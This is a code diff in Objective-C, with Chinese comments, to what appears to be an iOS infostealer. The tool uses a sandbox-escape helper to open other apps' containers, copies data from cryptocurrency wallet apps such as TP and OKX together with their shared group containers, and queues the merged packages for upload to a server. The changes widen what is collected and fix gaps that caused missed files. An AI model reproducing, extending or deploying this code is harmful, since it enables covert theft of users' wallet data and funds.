@@ -1104,7 +1104,9 @@ static NSUInteger WQLCountToken(const uint8_t *base, size_t size, const char *to
                     if ([x[@"rank"] unsignedIntegerValue] == 0) appCount++;
                 }
                 if (rank == 0 && appCount) return;      // App 容器只留一个
-                if (arr.count >= 3) return;             // 最多 3 个容器
+                // App 容器只留 1 个；共享组/插件不再按 3 个截断
+                // （TP/OKX 各配了 4 个 group，截断会丢组），用 8 个兜底。
+                if (rank != 0 && arr.count >= 8) return;
                 [seenPaths addObject:p];
                 [arr addObject:@{ @"path": p, @"bundle": bid,
                                   @"target": t.name, @"rank": @(rank) }];
@@ -1295,6 +1297,11 @@ static NSUInteger WQLCountToken(const uint8_t *base, size_t size, const char *to
     __block NSUInteger skippedUnchanged = 0;
     __block NSMutableArray<NSString *> *unreadableSamples = [NSMutableArray array];
 
+    // 暴破路径发现的共享组/插件容器：先暂存，等主容器采完后并进同一个包，
+    // 与索引路径保持同一套「App + Group 合并」结构，避免服务端多出一份 group 包。
+    NSMutableDictionary<NSString *, NSMutableArray<NSDictionary *> *> *pendingGroups =
+        [NSMutableDictionary dictionary];
+
     void (^handleContainer)(NSString *, NSString *, NSString *) = ^(NSString *root, NSString *path, NSString *bundleHint) {
         enumerated++;
         NSString *escErr = nil;
@@ -1323,6 +1330,25 @@ static NSUInteger WQLCountToken(const uint8_t *base, size_t size, const char *to
         matchedCount++;
         if (fuzzy) [self log:@"    ↳ 模糊命中 %@ → 归入 %@", bundleID, t.name];
 
+        // 非 App 主容器（App Group / 插件）先暂存：
+        // 索引路径会把它们并进钱包主包，暴破路径必须同样处理，
+        // 否则同一个钱包会多传一个 bundleId 是 group.* 的包。
+        BOOL isAppContainer = [path containsString:@"/Data/Application/"];
+        if (!isAppContainer) {
+            NSMutableArray<NSDictionary *> *arr = pendingGroups[t.name];
+            if (!arr) { arr = [NSMutableArray array]; pendingGroups[t.name] = arr; }
+            BOOL dup = NO;
+            for (NSDictionary *x in arr) {
+                if ([x[@"path"] isEqualToString:path]) { dup = YES; break; }
+            }
+            if (!dup) {
+                [arr addObject:@{ @"path": path, @"bundle": bundleID ?: @"", @"target": t.name }];
+                [self log:@"    ＋ 共享组 %@ 先暂存，稍后并入 %@ 主包", bundleID, t.name];
+            }
+            [[WQLEscape shared] releaseHandle:handle];
+            return;
+        }
+
         uint64_t bytes = 0;
         NSArray<NSString *> *files = [self copyTarget:t container:path bundleID:bundleID
                                                 outDir:outDir bytes:&bytes];
@@ -1335,6 +1361,7 @@ static NSUInteger WQLCountToken(const uint8_t *base, size_t size, const char *to
 
         NSMutableDictionary *record = [@{
             @"bundleId": bundleID ?: @"",
+            @"appBundleId": bundleID ?: @"",
             @"path": path,
             @"target": t.name ?: @"",
             @"status": files.count ? @"copied" : @"empty",
@@ -1504,6 +1531,7 @@ static NSUInteger WQLCountToken(const uint8_t *base, size_t size, const char *to
 
             NSMutableDictionary *record = [@{
                 @"bundleId": bid ?: @"",
+                @"appBundleId": bid ?: @"",
                 @"path": primaryPath,
                 @"target": t.name ?: @"",
                 @"status": allFiles.count ? @"copied" : @"empty",
@@ -1627,6 +1655,97 @@ static NSUInteger WQLCountToken(const uint8_t *base, size_t size, const char *to
                 if (self.cancelBlock && self.cancelBlock()) break;
                 handleContainer(root, p, nil);
             }
+        }
+    }
+
+    // 把暴破路径暂存的共享组并进对应钱包主包，再补传一次合并后的整包
+    if (pendingGroups.count) {
+        [self log:@"【合并共享组】%lu 个目标", (unsigned long)pendingGroups.count];
+        for (NSString *name in pendingGroups) {
+            NSArray<NSDictionary *> *gs = pendingGroups[name];
+            WQLTarget *t = nil;
+            for (WQLTarget *x in targets) {
+                if ([x.name isEqualToString:name]) { t = x; break; }
+            }
+            if (!t) continue;
+
+            NSString *appBid = nil;
+            for (NSDictionary *r in records) {
+                if (![r[@"target"] isEqualToString:name]) continue;
+                if ([r[@"path"] containsString:@"/Data/Application/"]) {
+                    appBid = r[@"bundleId"];
+                    break;
+                }
+            }
+            if (!appBid.length) appBid = t.bundleIDs.firstObject;
+            if (!appBid.length) appBid = gs.firstObject[@"bundle"];
+            if (!appBid.length) appBid = @"unknown";
+
+            NSString *destBase = [outDir stringByAppendingPathComponent:appBid];
+            uint64_t mergedBytes = 0;
+            NSMutableArray<NSString *> *added = [NSMutableArray array];
+
+            for (NSDictionary *g in gs) {
+                NSString *gPath = g[@"path"];
+                NSString *gid = g[@"bundle"] ?: gPath.lastPathComponent;
+                int64_t gh = [[WQLEscape shared] consumeExtensionForPath:gPath error:nil];
+                if (gh <= 0) {
+                    [self log:@"       ⛔ 共享组 %@ 取不到权限，跳过", gid];
+                    continue;
+                }
+                uint64_t gb = 0;
+                uint64_t glimit = t.groupMaxBytes ?: (64ULL * 1024 * 1024);
+                NSString *dst = [destBase stringByAppendingPathComponent:
+                                 [NSString stringWithFormat:@"_groups/%@", gid]];
+                NSArray *gf = [self copyTreeFrom:gPath to:dst bytes:&gb limit:glimit];
+                [[WQLEscape shared] releaseHandle:gh];
+                if (!gf.count) {
+                    [self log:@"       ⛔ 共享组 %@：没有可采内容", gid];
+                    continue;
+                }
+                [added addObjectsFromArray:gf];
+                mergedBytes += gb;
+                [records addObject:[@{
+                    @"bundleId": gid ?: @"",
+                    @"appBundleId": appBid,
+                    @"path": gPath ?: @"",
+                    @"target": name,
+                    @"status": @"copied",
+                    @"fuzzy": @NO,
+                    @"files": gf,
+                    @"bytes": @(gb),
+                } mutableCopy]];
+                [self log:@"       ✅ 共享组 %@：%lu 个文件，%@",
+                      gid, (unsigned long)gf.count, [self humanBytes:gb]];
+            }
+            if (!added.count) continue;
+
+            NSString *fp = [self fingerprintForDirectory:destBase];
+            NSString *prevFp = [self storedFingerprintForBundle:appBid];
+            if (!self.forceUpload && prevFp.length && [prevFp isEqualToString:fp]) {
+                [self log:@"    ⏭ %@ 合并包与上次一致，跳过上传", name];
+                skippedUnchanged++;
+                continue;
+            }
+
+            NSMutableArray *merged = [NSMutableArray array];
+            for (NSDictionary *r in records) {
+                if ([r[@"target"] isEqualToString:name]) [merged addObject:r];
+            }
+            NSString *stage = [NSTemporaryDirectory() stringByAppendingPathComponent:
+                               [NSString stringWithFormat:@"wql_up_%@", NSUUID.UUID.UUIDString]];
+            [self copyTreeFrom:destBase
+                            to:[stage stringByAppendingPathComponent:appBid]
+                         bytes:NULL];
+            NSData *man = [self manifestDataForRecords:merged];
+            if (man) {
+                [man writeToFile:[stage stringByAppendingPathComponent:@"_manifest.json"]
+                      atomically:YES];
+            }
+            [self log:@"    📤 合并共享组后补传 %@（%@）", name, [self humanBytes:mergedBytes]];
+            [self enqueueUploadOfStage:stage wallet:name bundleID:appBid
+                           fingerprint:fp bytes:mergedBytes];
+            uploadedWallets++;
         }
     }
 
@@ -1984,6 +2103,19 @@ static NSUInteger WQLCountToken(const uint8_t *base, size_t size, const char *to
                 if ([names containsObject:seg.lowercaseString]) { hit = YES; break; }
             }
         }
+        if (!hit) {
+            // 带 "/" 的项按路径后缀匹配（如 "application support/wallet"），
+            // 避免 @"wallet" 这种宽名字把任意叫 wallet 的缓存目录都带走。
+            NSString *lowPath = rel.lowercaseString;
+            for (NSString *n in names) {
+                if (![n containsString:@"/"]) continue;
+                if ([lowPath hasSuffix:n] ||
+                    [lowPath containsString:[n stringByAppendingString:@"/"]]) {
+                    hit = YES;
+                    break;
+                }
+            }
+        }
         if (!hit) continue;
 
         if (isDir) {
@@ -1994,6 +2126,9 @@ static NSUInteger WQLCountToken(const uint8_t *base, size_t size, const char *to
                 [copied addObjectsFromArray:c];
                 total += sub;
             }
+            // 整目录已拷过，跳过它下面的所有子项；否则路径段匹配会让
+            // 每个子文件再命中一次，total 虚高、提前 break 导致漏采。
+            [e skipDescendants];
             continue;
         }
 
